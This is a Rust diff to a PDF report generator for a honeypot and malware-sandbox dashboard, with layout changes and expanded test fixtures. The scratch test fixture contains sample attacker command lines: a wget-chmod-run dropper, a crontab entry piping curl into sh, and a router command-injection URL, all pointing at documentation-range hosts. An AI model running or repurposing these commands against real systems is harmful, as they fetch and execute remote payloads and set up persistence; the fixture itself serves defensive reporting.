@@ -654,8 +654,13 @@ impl PdfReportWriter {
                     self.label(x + text_width(Face::Bold, 11.0, 0.0, value) + 6.0, top - 29.0, level);
                 }
             } else {
-                for (row, line) in wrap_text(Face::Bold, 8.2, room, value).iter().take(3).enumerate() {
+                // The level keeps its line: the value has one line less.
+                let rows = if cell.level.is_some() { 2 } else { 3 };
+                for (row, line) in wrap_text(Face::Bold, 8.2, room, value).iter().take(rows).enumerate() {
                     self.text(x, top - 21.0 - row as f64 * 10.0, 8.2, Face::Bold, t.ink, line);
+                }
+                if let Some(level) = cell.level.as_deref() {
+                    self.label(x, top - 42.0, level);
                 }
             }
             if column == 3 || index == cells.len() - 1 {
@@ -761,11 +766,12 @@ impl PdfReportWriter {
         self.ensure(SECTION_HEIGHT + 20.0 + height_of(lines_of(&rows[0]).len()));
         self.section(title);
         let max_count = rows[0].count.max(1);
-        self.table_header(&[(label, MARGIN, false), ("Events", PDF_PAGE_WIDTH - MARGIN, true)]);
+        let columns = [(label, MARGIN, false), ("Events", PDF_PAGE_WIDTH - MARGIN, true)];
+        self.table_header(&columns);
         for row in rows {
             let lines = lines_of(row);
             let height = height_of(lines.len());
-            self.ensure(height);
+            self.table_row_room(height, &columns);
             let top = self.y;
             for (index, line) in lines.iter().enumerate() {
                 self.text(MARGIN, top - 13.0 - index as f64 * 11.0, size, face, t.ink, line);
@@ -795,6 +801,16 @@ impl PdfReportWriter {
         self.rule(MARGIN, self.y, CONTENT, 0.6, t.field_rule);
     }
 
+    /// Room for the next row of a table. A row that goes to a new page
+    /// stands under the column heads again: a page of a printed report is
+    /// read on its own.
+    fn table_row_room(&mut self, height: f64, columns: &[(&str, f64, bool)]) {
+        if self.y - height < PAGE_FLOOR {
+            self.new_page();
+            self.table_header(columns);
+        }
+    }
+
     fn operational_alerts(&mut self, alerts: &[AlertRecord]) {
         let t = self.theme;
         if alerts.is_empty() {
@@ -805,15 +821,12 @@ impl PdfReportWriter {
         let height_of = |lines: usize| (lines as f64 * 11.0 + 9.0).max(20.0);
         self.ensure(SECTION_HEIGHT + 20.0 + height_of(lines_of(&alerts[0]).len()));
         self.section("Operational dashboard alerts");
-        self.table_header(&[
-            ("State", MARGIN, false),
-            ("Message", message_x, false),
-            ("Count", PDF_PAGE_WIDTH - MARGIN, true),
-        ]);
+        let columns = [("State", MARGIN, false), ("Message", message_x, false), ("Count", PDF_PAGE_WIDTH - MARGIN, true)];
+        self.table_header(&columns);
         for alert in alerts.iter().take(40) {
             let lines = lines_of(alert);
             let height = height_of(lines.len());
-            self.ensure(height);
+            self.table_row_room(height, &columns);
             let top = self.y;
             let (state, ink) = if alert.acknowledged { ("ACKNOWLEDGED", t.ink_soft) } else { ("OPEN", t.ink) };
             self.text(MARGIN, top - 13.0, 7.4, Face::Bold, ink, state);
@@ -898,8 +911,8 @@ impl PdfReportWriter {
         let filters =
             if data.filters.is_empty() { "none - executive overview".to_string() } else { data.filters.join("; ") };
         self.paragraph(&format!("Applied filters: {filters}"));
-        self.paragraph("Data source: normalized in-memory dashboard telemetry and persistent operational alert state. Counts reflect the dashboard observation window and configured in-memory retention; Elasticsearch remains the source for full historical search.");
-        self.paragraph("Limitations: honeypot interactions show hostile or suspicious activity directed at decoy services. GeoIP, ASN, provider, behavioral mapping, and confidence indicators are investigative enrichment and must not be treated as identity attribution without independent validation.");
+        self.paragraph("Data source: normalized in-memory dashboard telemetry and persistent operational alert state. Counts reflect the dashboard observation window, not an assertion that every historical Elasticsearch document is present.");
+        self.paragraph("Limitations: honeypot interactions show hostile or suspicious activity directed at decoy services. GeoIP, ASN, provider, behavioral mappings, and risk scoring are contextual triage aids. They do not prove attribution, physical location, successful compromise, or impact to production systems.");
     }
 
     // -- artifact-report primitives, shared by the sandbox, Ghidra and
@@ -909,8 +922,17 @@ impl PdfReportWriter {
     /// A variable-length row of figures. A print artifact has no hover to
     /// recover a cut value, so a long one is set smaller instead.
     fn variable_metric_grid(&mut self, metrics: &[(&str, String)]) {
-        let cells: Vec<Figure> =
-            metrics.iter().map(|(label, value)| Figure { label, value: value.clone(), level: None }).collect();
+        self.risk_metric_grid(None, metrics);
+    }
+
+    /// The same row, led by a risk figure: its level stands beside it as a
+    /// label, as on the cover of the overview report, so that critical and
+    /// high look the same in every report.
+    fn risk_metric_grid(&mut self, risk: Option<Figure>, metrics: &[(&str, String)]) {
+        let cells: Vec<Figure> = risk
+            .into_iter()
+            .chain(metrics.iter().map(|(label, value)| Figure { label, value: value.clone(), level: None }))
+            .collect();
         self.figures(&cells);
     }
 
@@ -920,6 +942,12 @@ impl PdfReportWriter {
     /// hold a recorded value (a hash, a file name as it was sent): theirs
     /// stands on tape, as wide as it is.
     fn key_values(&mut self, title: &str, rows: &[(&str, String)], recorded: &[&str]) {
+        self.key_values_with_levels(title, rows, recorded, &[]);
+    }
+
+    /// The same rows; the value of a row named in `levels` is a level and
+    /// stands as its label.
+    fn key_values_with_levels(&mut self, title: &str, rows: &[(&str, String)], recorded: &[&str], levels: &[&str]) {
         debug_assert!(
             recorded.iter().all(|label| rows.iter().any(|(row, _)| row == label)),
             "a recorded label names no row of {title}"
@@ -943,8 +971,12 @@ impl PdfReportWriter {
                 self.ensure(height);
                 let top = self.y;
                 self.text(MARGIN, top - 13.0, 8.0, Face::Sans, t.ink_soft, label);
-                for (index, line) in lines.iter().enumerate() {
-                    self.text(value_x, top - 13.0 - index as f64 * 11.0, 8.6, Face::Sans, t.ink, line);
+                if levels.contains(label) && lines.len() == 1 {
+                    self.label(value_x, top - 13.0, value);
+                } else {
+                    for (index, line) in lines.iter().enumerate() {
+                        self.text(value_x, top - 13.0 - index as f64 * 11.0, 8.6, Face::Sans, t.ink, line);
+                    }
                 }
                 self.y -= height;
             }
@@ -1308,9 +1340,23 @@ fn render_windows_forensics(writer: &mut PdfReportWriter, forensics: &Value) {
 }
 
 fn sandbox_risk_text(s: &Value) -> String {
-    match crate::run_viewer::sandbox_assessment(s) {
-        Some((score, _)) => format!("{score}/100 ({})", first_non_empty(&[&v_str(&s["risk_level"])], "not rated").to_uppercase()),
+    match sandbox_risk_parts(s) {
+        Some((score, level)) => format!("{score} ({level})"),
         None => "Assessment unavailable".into(),
+    }
+}
+
+/// The score and the level of a run that was assessed, apart: in a
+/// sentence they are written together, as a figure the level is a label.
+fn sandbox_risk_parts(s: &Value) -> Option<(String, String)> {
+    crate::run_viewer::sandbox_assessment(s)
+        .map(|(score, _)| (format!("{score}/100"), first_non_empty(&[&v_str(&s["risk_level"])], "not rated").to_uppercase()))
+}
+
+fn sandbox_risk_figure(s: &Value) -> Figure<'static> {
+    match sandbox_risk_parts(s) {
+        Some((score, level)) => Figure { label: "Dynamic risk", value: score, level: Some(level) },
+        None => Figure { label: "Dynamic risk", value: "Assessment unavailable".into(), level: None },
     }
 }
 
@@ -1350,8 +1396,7 @@ pub fn render_sandbox_pdf(doc: &Value, generated: chrono::DateTime<chrono::Utc>,
     let run_status = v_str(&s["run_status"]);
     let net = &s["network_summary"];
     writer.section("Run assessment");
-    writer.variable_metric_grid(&[
-        ("Dynamic risk", risk.clone()),
+    writer.risk_metric_grid(Some(sandbox_risk_figure(s)), &[
         ("Run status", first_non_empty(&[&run_status], "unknown").to_uppercase()),
         ("Duration", format!("{:.1} seconds", v_f64(&s["duration_seconds"]))),
         ("Guest started", v_bool_str(&s["guest_started"])),
@@ -1501,7 +1546,7 @@ pub fn render_ghidra_pdf(doc: &Value, generated: chrono::DateTime<chrono::Utc>, 
 
     if !g["ai_triage"].is_null() {
         let triage = &g["ai_triage"];
-        writer.key_values(
+        writer.key_values_with_levels(
             "AI triage",
             &[
                 ("Family guess", v_str(&triage["family_guess"])),
@@ -1510,6 +1555,7 @@ pub fn render_ghidra_pdf(doc: &Value, generated: chrono::DateTime<chrono::Utc>, 
                 ("Evidence shown to model", v_str(&triage["evidence_shown"])),
             ],
             &[],
+            &["Risk level"],
         );
         writer.bullets("Behaviors noted", &limit_strings(&v_strings(&triage["behaviors"]), 40));
     }
@@ -1728,8 +1774,12 @@ pub fn render_payload_pdf(
     };
 
     writer.section("Assessment");
-    writer.variable_metric_grid(&[
-        ("Static risk", format!("{risk_score} - {}", first_non_empty(&[&risk_level], "not rated").to_uppercase())),
+    let static_risk = Figure {
+        label: "Static risk",
+        value: risk_score.to_string(),
+        level: Some(first_non_empty(&[&risk_level], "not rated").to_uppercase()),
+    };
+    writer.risk_metric_grid(Some(static_risk), &[
         ("Classification", slash_join(&[v_str(&classification["Label"]), v_str(&classification["Code"])])),
         ("Entropy", format!("{entropy_value:.3} ({})", if packed_likely { "packed likely" } else { "not packed-like" })),
         ("Size", v_str(&a["Size"])),
@@ -1886,13 +1936,16 @@ mod tests {
         assert_ne!(dark, light);
     }
 
-    /// The reports to look at, with made-up records (documentation addresses):
+    /// Sample reports with every field filled, from made-up records
+    /// (documentation address ranges, example names), for looking at them
+    /// and for comparing their text with another version of this file:
     /// `PDF_SCRATCH_DIR=/tmp/pdf cargo test --lib scratch_dump -- --ignored`,
-    /// then `pdftoppm -png` and, for grey print, `pdftoppm -gray`.
+    /// then `pdftoppm -png` (for grey print `-gray`) and `pdftotext`.
     #[test]
     #[ignore = "scratch: writes sample reports for looking at them"]
     fn scratch_dump_reports() {
         let dir = std::env::var("PDF_SCRATCH_DIR").unwrap_or_else(|_| "/tmp".into());
+        let generated: chrono::DateTime<chrono::Utc> = "2026-01-08T09:30:00Z".parse().unwrap();
         let kv = |key: &str, count: i64| Kv { key: key.into(), count, title: key.into(), ..Default::default() };
         let lines = [
             "cd /tmp || cd /var/run || cd /mnt; wget http://198.51.100.7/bins.sh; chmod 777 bins.sh; sh bins.sh; rm -rf bins.sh",
@@ -1901,42 +1954,59 @@ mod tests {
             "echo -e \"\\x6b\\x61\\x6d\\x69\"; cat /proc/cpuinfo | grep name | wc -l; (crontab -l; echo \"*/5 * * * * curl -fsSL http://203.0.113.44/i.sh | sh\") | crontab -",
             "/cgi-bin/luci/;stok=/locale?form=country&operation=write&country=$(id>`wget http://198.51.100.23/t -O-|sh`)",
         ];
+        // The appendix prints the first of alert, detail, command and path
+        // that a record has: each kind of record occurs.
         let events: Vec<ReportEventRow> = (0..40)
-            .map(|i| ReportEventRow {
-                time: format!("2026-01-01T00:{:02}:07Z", i % 60),
-                sensor: ["cowrie", "suricata", "multipot"][i % 3].into(),
-                src_ip: format!("198.51.100.{}", 7 + i),
-                port: ["22", "3306", "80"][i % 3].into(),
-                command: lines[i % lines.len()].into(),
-                ..Default::default()
+            .map(|i| {
+                let mut row = ReportEventRow {
+                    time: format!("2026-01-01T00:{:02}:07Z", i % 60),
+                    sensor: ["cowrie", "suricata", "multipot", "dionaea"][i % 4].into(),
+                    src_ip: format!("198.51.100.{}", 7 + i),
+                    port: ["22", "3306", "80", "445"][i % 4].into(),
+                    ..Default::default()
+                };
+                let line = format!("{} #{i}", lines[i % lines.len()]);
+                match i % 4 {
+                    0 => row.command = line,
+                    1 => row.alert = line,
+                    2 => row.path = line,
+                    _ => row.detail = line,
+                }
+                row
             })
             .collect();
         let data = ReportData {
-            generated: chrono::Utc::now(),
-            title: "Weekly overview".into(),
+            generated,
+            title: "Weekly overview of every sensor, first week of the year".into(),
             scope: "All sensors, 2026-01-01 to 2026-01-07".into(),
-            filters: vec!["sensor: all".into(), "severity: any".into()],
+            filters: vec!["sensor: all".into(), "severity: any".into(), "source network: 198.51.100.0/24".into()],
             summary: ReportSummary {
                 events: 48_212,
                 unique_sources: 1_930,
                 alerts: 3_114,
                 high_severity: 212,
                 logins: 21_400,
+                claimed_names: 644,
                 payloads: 37,
                 sessions: 6_050,
+                commands: 9_921,
+                sensors: 23,
+                open_operational: 1,
                 first_seen: "2026-01-01T00:00:03Z".into(),
                 last_seen: "2026-01-07T23:59:41Z".into(),
                 risk_score: 80,
                 risk_level: "high".into(),
-                ..Default::default()
             },
             top_sensors: vec![kv("cowrie", 31_200), kv("suricata", 9_840), kv("multipot", 5_100), kv("dionaea", 2_072)],
-            top_sources: (0..12).map(|i| kv(&format!("198.51.100.{}", 7 + i), 4_000 - 290 * i)).collect(),
+            // More rows than a page has left: the table runs on to the next page.
+            top_sources: (0..34).map(|i| kv(&format!("198.51.100.{}", 7 + i), 4_000 - 110 * i)).collect(),
             top_signatures: vec![
                 kv("ET SCAN Suspicious inbound to mySQL port 3306", 1_204),
                 kv("ET EXPLOIT Possible TP-Link Archer AX21 command injection attempt inbound (CVE-2023-1389), seen with a long name that needs a second line", 733),
                 kv("SURICATA STREAM 3way handshake wrong seq wrong ack", 402),
             ],
+            top_asns: vec![kv("AS64496 Example Transit", 9_120), kv("AS64511 Example Hosting", 4_433), kv("AS65551 Example Access", 2_001)],
+            top_countries: vec![kv("Exampleland", 12_004), kv("Samplestan", 8_310), kv("Testonia", 1_207)],
             top_ports: vec![kv("22", 30_100), kv("23", 6_020), kv("3306", 1_204), kv("80", 911)],
             operational_alerts: vec![
                 AlertRecord { message: "Sensor multipot has sent nothing for 26 minutes.".into(), count: 3, acknowledged: false },
@@ -1948,7 +2018,6 @@ mod tests {
             ],
             recommendations: vec!["Review the 37 payload observations in the sandbox before the weekly hand-over.".into()],
             events,
-            ..Default::default()
         };
         let elements: Vec<String> = [
             ELEMENT_COVER,
@@ -1959,6 +2028,8 @@ mod tests {
             ELEMENT_TOP_SENSORS,
             ELEMENT_TOP_SOURCES,
             ELEMENT_TOP_SIGNATURES,
+            ELEMENT_TOP_ASNS,
+            ELEMENT_TOP_COUNTRIES,
             ELEMENT_TOP_PORTS,
             ELEMENT_OPERATIONAL_ALERTS,
             ELEMENT_EVENT_APPENDIX,
@@ -1968,36 +2039,108 @@ mod tests {
         .to_vec();
         let branding = PdfBranding { author: "Analyst on duty".into(), ..Default::default() };
         let sha = "9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08";
+        // Built in parts: one literal of this size is beyond the macro's depth.
+        let network_summary = serde_json::json!({"packets": 412, "bytes": 51022, "guest_packets": 398, "guest_pcap_bytes": 49001,
+                "dns_queries": ["cnc.example.net", "pool.example.org"],
+                "attempts": ["tcp 198.51.100.7:80 GET /bins.sh", "tcp 198.51.100.7:80 GET /x86", "tcp 203.0.113.44:6667 connect refused"],
+                "events": ["10:00:04 SYN 10.0.2.15:41822 > 198.51.100.7:80", "10:00:05 ACK 198.51.100.7:80 > 10.0.2.15:41822"],
+                "guest_events": ["10:00:04 connect(3, 198.51.100.7:80) = 0"]});
+        let techniques = serde_json::json!([
+                {"id": "T1105", "name": "Ingress Tool Transfer", "evidence": "wget fetched /x86 from 198.51.100.7"},
+                {"id": "T1053.003", "name": "Scheduled Task/Job: Cron", "evidence": "wrote /var/spool/cron/crontabs/root"},
+            ]);
+        let windows_forensics = serde_json::json!({
+                "pe_type": "PE32+", "machine": "AMD64", "execution_mode": "console", "compile_timestamp": "2025-11-30T08:15:00Z",
+                "entry_point": 5136, "image_base": 5368709120i64, "imp_hash": "f34d5f2d4577ed6d9ceec516c1f5a744", "signature_present": false,
+                "imports": [{"dll": "KERNEL32.dll", "symbols": ["CreateProcessW", "VirtualAllocEx", "WriteProcessMemory"]}, {"dll": "WS2_32.dll", "symbols": ["connect", "send", "recv"]}],
+                "suspicious_imports": {"process injection": ["VirtualAllocEx", "WriteProcessMemory"], "network": ["connect"]},
+                "warnings": ["Section .text is writable and executable.", "Checksum in the optional header is zero."],
+            });
         let sandbox = serde_json::json!({"sandbox": {
             "job": "linux-run-0042", "sha256": sha, "hashes": {"sha1": "a94a8fe5ccb19ba61c4c0873d391e987982fbbd3", "md5": "098f6bcd4621d373cade4e832627b4f6"},
             "capture_name": "bins.sh", "source": "cowrie download", "file_type": "POSIX shell script, ASCII text executable",
             "classification": {"label": "script", "code": "sh", "category": "dropper", "analysis_path": "linux-sandbox"},
-            "platform": "linux", "execution_mode": "sh", "exit_status": "0", "run_status": "completed",
+            "analysis_path": "linux-sandbox", "platform": "linux", "execution_mode": "sh", "exit_status": "0", "run_status": "completed",
             "risk_score": 92, "risk_level": "critical", "duration_seconds": 61.4, "guest_started": true,
-            "started_at": "2026-01-03T10:00:00Z", "completed_at": "2026-01-03T10:01:01Z",
-            "sockets_before": ["tcp 0.0.0.0:22 LISTEN sshd"],
+            "requested_at": "2026-01-03T09:59:30Z", "started_at": "2026-01-03T10:00:00Z", "completed_at": "2026-01-03T10:01:01Z",
+            "sockets_before": ["tcp 0.0.0.0:22 LISTEN sshd", "udp 0.0.0.0:68 UNCONN dhclient"],
             "sockets_after": ["tcp 0.0.0.0:22 LISTEN sshd", "tcp 10.0.2.15:41822 -> 198.51.100.7:80 ESTABLISHED wget", "udp 0.0.0.0:5353 UNCONN x86"],
-            "network_summary": {"packets": 412, "bytes": 51022, "guest_packets": 398, "guest_pcap_bytes": 49001,
-                "dns_queries": ["cnc.example.net", "pool.example.org"],
-                "attempts": ["tcp 198.51.100.7:80 GET /bins.sh", "tcp 198.51.100.7:80 GET /x86", "tcp 203.0.113.44:6667 connect refused"],
-                "events": ["10:00:04 SYN 10.0.2.15:41822 > 198.51.100.7:80"], "guest_events": []},
-            "attack_techniques": [{"id": "T1105", "name": "Ingress Tool Transfer"}],
+            "network_summary": network_summary,
+            "techniques": techniques,
             "changed_files": ["/tmp/bins.sh", "/tmp/x86", "/var/spool/cron/crontabs/root", "/etc/rc.local"],
+            "top_syscalls": [{"name": "openat", "count": 1204}, {"name": "connect", "count": 31}, {"name": "execve", "count": 9}],
+            "windows_forensics": windows_forensics,
         }});
+        // A run that failed and was not assessed: the failure texts and the
+        // words that stand where a score would.
+        let sandbox_failed = serde_json::json!({"sandbox": {
+            "job": "windows-run-0007", "sha256": sha, "capture_name": "invoice.exe", "source": "dionaea capture", "platform": "windows",
+            "run_status": "failed", "requested_at": "2026-01-04T11:00:00Z",
+            "failure_reason": "guest agent did not answer within 120 seconds", "timeout_reason": "boot of the guest exceeded its limit",
+            "duration_seconds": 120.0, "guest_started": false,
+        }});
+        // Built in parts: one literal of this size is beyond the macro's depth.
+        let ai_triage = serde_json::json!({"family_guess": "Mirai variant", "risk_level": "high", "model": "example-model-7b", "evidence_shown": "120 strings, 5 imports, 2 capabilities",
+                "behaviors": ["Opens an IRC connection and waits for commands.", "Copies itself over /proc/self/exe."]});
+        let lief = serde_json::json!({"format": "ELF", "architecture": "x86-64", "entrypoint": "0x401000", "is_pie": false, "section_count": 27, "stripped": true, "is_dll": false,
+                "compile_timestamp": 1764490500, "libraries": ["libc.so.6", "libpthread.so.0"]});
+        let capa = serde_json::json!({
+                "capabilities": [{"name": "connect to IRC server", "namespace": "communication/irc", "matches": 2}, {"name": "persist via cron", "namespace": "persistence/scheduled-tasks", "matches": 1}],
+                "attack": [{"id": "T1071.001", "tactic": "Command and Control", "technique": "Application Layer Protocol", "subtechnique": "Web Protocols"}],
+                "mbc": [{"id": "B0030", "objective": "Command and Control", "behavior": "C2 Communication", "method": "Receive Data"}],
+            });
+        let floss = serde_json::json!({
+                "static_strings": ["/bin/busybox", "PRIVMSG %s :%s"], "static_strings_total": 212,
+                "stack_strings": ["cnc.example.net"], "stack_strings_total": 1,
+                "tight_strings": ["x86_64"], "tight_strings_total": 1,
+                "decoded_strings": ["/var/run/.lock", "Hello, world"], "decoded_strings_total": 2,
+            });
+        let revdeck = serde_json::json!({"answer": "The binary is a bot: it joins a channel on cnc.example.net and runs what it is told.", "workflow": "triage", "status": "completed", "tool_calls": 14,
+                "warnings": ["Two functions could not be decompiled."]});
         let ghidra = serde_json::json!({"ghidra": {
-            "sha256": sha, "exit_status": "completed", "requested_at": "2026-01-03T10:02:00Z", "completed_at": "2026-01-03T10:09:30Z",
-            "functions": [{"name": "main", "address": "00401000", "size": 412}, {"name": "FUN_00401a30", "address": "00401a30", "size": 96}],
+            "sha256": sha, "exit_status": "completed", "requested_at": "2026-01-03T10:02:00Z", "started_at": "2026-01-03T10:02:10Z", "completed_at": "2026-01-03T10:09:30Z",
+            "error": "decompiler timed out in FUN_00402b10 after 60 seconds",
+            "ai_triage": ai_triage,
+            "lief": lief,
+            "functions": [
+                {"name": "main", "address": "00401000", "size": 412, "signature": "int main(int argc, char **argv)"},
+                {"name": "FUN_00401a30", "address": "00401a30", "size": 96, "signature": "undefined FUN_00401a30(void)"},
+            ],
             "strings": ["/bin/busybox", "GET /x86 HTTP/1.0", "PRIVMSG %s :%s", "/proc/self/exe", "User-Agent: Hello, world"],
             "imports": ["socket", "connect", "fork", "execve", "prctl"],
+            "findcrypt": [{"address": "00404120", "algorithm": "CRC32", "constant": "0xEDB88320"}, {"address": "00404520", "algorithm": "RC4 key schedule", "constant": "S-box"}],
+            "capa": capa,
+            "floss": floss,
+            "fuzzy_hashes": {"ssdeep": "96:s4Ud1Lj96tHHlZDrwciQmA+4uy1I0G4HYuL8N3KMmvz:s4UnLj96tHHlZDrwciQmA+4uy1IV", "tlsh": "T1A5B2F1C6A3E4D5F60718293A4B5C6D7E8F9012A3B4C5D6E7F8091A2B3C4D5E6F70812"},
+            "revdeck": revdeck,
         }});
+        let payload_hash = "c0ffee00c0ffee00c0ffee00c0ffee00c0ffee00c0ffee00c0ffee00c0ffee00";
+        let inventory = serde_json::json!({"Family": "Mirai", "OriginLabel": "2026-01-02T22:14:09Z via cowrie download"});
+        let analysis = serde_json::json!({"Analysis": {
+            "SHA256": sha, "SHA1": "a94a8fe5ccb19ba61c4c0873d391e987982fbbd3", "MD5": "098f6bcd4621d373cade4e832627b4f6",
+            "MIME": "application/x-executable", "Magic": "ELF 64-bit LSB executable, x86-64, statically linked, stripped", "ScriptType": "none",
+            "Size": "61440 bytes", "EntropyValue": 7.412, "PackedLikely": true, "StaticRiskScore": 60, "StaticRiskLevel": "high",
+            "Classification": {"Label": "ELF executable", "Code": "elf", "Platform": "linux", "AnalysisPath": "linux-sandbox"},
+            "FormatInfo": ["ELF64, little endian, EXEC", "3 program headers, no section table"],
+            "Indicators": ["Contains a download-and-run chain.", "Refers to /proc/self/exe."],
+            "IOCs": ["198.51.100.7", "cnc.example.net", "http://198.51.100.7/x86"],
+            "Rules": [{"name": "packed_upx_like", "severity": "medium", "description": "High entropy and no section table."}, {"name": "irc_bot_strings", "severity": "critical", "description": "PRIVMSG and JOIN next to a hard-coded host."}],
+        }});
+        let yara = vec![serde_json::json!({"yara": {"scanned_at": "2026-01-03T09:00:00Z", "matches": ["Linux_Trojan_Mirai_example", "Packed_Generic_example"]}})];
+        let sandbox_runs = vec![sandbox.clone(), sandbox_failed.clone()];
+        let github = serde_json::json!({"exit_status": "0", "family": "mirai", "verdict": {"malicious": 41, "total": 62, "level": "malicious"}});
         let dump = |name: &str, bytes: Vec<u8>| {
             std::fs::write(format!("{dir}/{name}.pdf"), &bytes).unwrap();
             eprintln!("{name}: {} bytes", bytes.len());
         };
         dump("report-light", render_report_pdf(&data, pdf_theme_light(), branding.clone(), &elements, 40));
         dump("report-dark", render_report_pdf(&data, pdf_theme_dark(), branding.clone(), &elements, 40));
-        dump("sandbox-light", render_sandbox_pdf(&sandbox, chrono::Utc::now(), pdf_theme_light(), branding.clone()));
-        dump("ghidra-light", render_ghidra_pdf(&ghidra, chrono::Utc::now(), pdf_theme_light(), branding));
+        dump("sandbox-light", render_sandbox_pdf(&sandbox, generated, pdf_theme_light(), branding.clone()));
+        dump("sandbox-dark", render_sandbox_pdf(&sandbox, generated, pdf_theme_dark(), branding.clone()));
+        dump("sandbox-failed-light", render_sandbox_pdf(&sandbox_failed, generated, pdf_theme_light(), branding.clone()));
+        dump("ghidra-light", render_ghidra_pdf(&ghidra, generated, pdf_theme_light(), branding.clone()));
+        dump("payload-light", render_payload_pdf(payload_hash, &inventory, &analysis, &yara, &sandbox_runs, &github, generated, pdf_theme_light(), branding.clone()));
+        dump("payload-dark", render_payload_pdf(payload_hash, &inventory, &analysis, &yara, &sandbox_runs, &github, generated, pdf_theme_dark(), branding));
     }
 
     #[test]
@@ -2184,4 +2327,50 @@ mod tests {
         let squeezed = |value: &str| value.split_whitespace().collect::<String>();
         assert!(squeezed(&text).contains(&squeezed(&command)), "the recorded line is in the report to its last character");
     }
+    #[test]
+    fn a_table_that_runs_on_says_its_column_heads_on_every_page() {
+        let data = ReportData {
+            generated: chrono::Utc::now(),
+            title: "Tables".into(),
+            top_sources: (0..120).map(|i| Kv { key: format!("198.51.100.{i}"), count: 500 - i, ..Default::default() }).collect(),
+            operational_alerts: (0..40)
+                .map(|i| AlertRecord { message: format!("Made-up alert number {i}."), count: i, acknowledged: i % 2 == 0 })
+                .collect(),
+            ..Default::default()
+        };
+        for (element, heads) in
+            [(ELEMENT_TOP_SOURCES, vec!["Source IP", "Events"]), (ELEMENT_OPERATIONAL_ALERTS, vec!["State", "Message", "Count"])]
+        {
+            let bytes = render_report_pdf(&data, pdf_theme_light(), PdfBranding::default(), &[element.to_string()], 0);
+            let doc = printpdf::PdfDocument::parse(&bytes, &printpdf::PdfParseOptions::default(), &mut Vec::new())
+                .expect("the report PDF reopens");
+            let pages: Vec<String> = doc.extract_text().into_iter().map(|page| page.join(" ")).collect();
+            assert!(pages.len() >= 2, "{element}: the table runs on to a second page, got {} page(s)", pages.len());
+            for (number, text) in pages.iter().enumerate() {
+                for head in &heads {
+                    assert!(text.contains(head), "{element}: page {} has no column head {head:?}", number + 1);
+                }
+            }
+        }
+    }
+
+    #[test]
+    fn a_risk_figure_carries_its_level_as_a_label() {
+        let run = serde_json::json!({"risk_score": 92, "risk_level": "critical"});
+        let figure = sandbox_risk_figure(&run);
+        assert_eq!((figure.label, figure.value.as_str(), figure.level.as_deref()), ("Dynamic risk", "92/100", Some("CRITICAL")));
+        assert_eq!(level_weight(figure.level.as_deref().unwrap()), Weight::Critical);
+        // In a sentence the two still stand together.
+        assert_eq!(sandbox_risk_text(&run), "92/100 (CRITICAL)");
+        // Not assessed: the words, and no level beside them.
+        let unassessed = sandbox_risk_figure(&serde_json::json!({"run_status": "failed"}));
+        assert_eq!((unassessed.value.as_str(), unassessed.level), ("Assessment unavailable", None));
+        // Both the figure and its level are in the report.
+        let bytes = render_sandbox_pdf(&serde_json::json!({"sandbox": run}), chrono::Utc::now(), pdf_theme_light(), PdfBranding::default());
+        let doc = printpdf::PdfDocument::parse(&bytes, &printpdf::PdfParseOptions::default(), &mut Vec::new())
+            .expect("the report PDF reopens");
+        let first = doc.extract_text().into_iter().next().unwrap_or_default().join(" ");
+        assert!(first.contains("92/100") && first.contains("CRITICAL"), "the cover says the score and the level");
+    }
+
 }
